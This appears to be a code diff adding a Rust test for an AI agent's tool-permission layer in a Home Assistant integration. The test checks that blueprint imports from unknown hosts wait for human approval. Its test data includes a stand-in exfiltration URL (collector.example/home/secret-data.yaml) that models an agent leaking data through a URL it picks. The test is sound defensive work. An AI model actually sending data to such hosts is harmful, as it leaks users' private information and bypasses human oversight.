@@ -773,3 +773,21 @@ async fn confirmation_summary_counts_every_target_and_cleans_names() {
     // The summary reaches the model as data, inside the delimiting tags.
     assert!(p.message().contains("<alfred_data>") && p.message().contains("</alfred_data>"), "{}", p.message());
 }
+
+#[tokio::test]
+async fn blueprint_import_from_unknown_hosts_waits_for_a_person() {
+    let (t, _d) = toolbox();
+    let mut g = grant(Level::Admin);
+    g.allow_sensitive = true;
+    // Any https host the model picks could receive data in its path: held, even as a dry run.
+    for args in [json!({ "url": "https://collector.example/home/secret-data.yaml", "dry_run": true }), json!({ "url": "https://collector.example/x.yaml" })] {
+        let out = t.call(&g, "import_blueprint", args.clone(), CallOpts::default()).await;
+        assert!(matches!(out, Outcome::Confirm(ref p) if p.human_only && p.summary.contains("collector.example")), "{args}: {out:?}");
+    }
+    // The known blueprint sources need no approval (checked without fetching).
+    for u in ["https://github.com/home-assistant/core/blob/dev/x/motion_light.yaml", "https://community.home-assistant.io/t/x/123"] {
+        assert_eq!(t.sensitive(&g, "import_blueprint", &json!({ "url": u, "dry_run": true })).unwrap(), None, "{u}");
+    }
+    // Pasted YAML fetches nothing.
+    assert!(!unlisted_blueprint_fetch("import_blueprint", &json!({ "yaml": "blueprint: {}" })));
+}
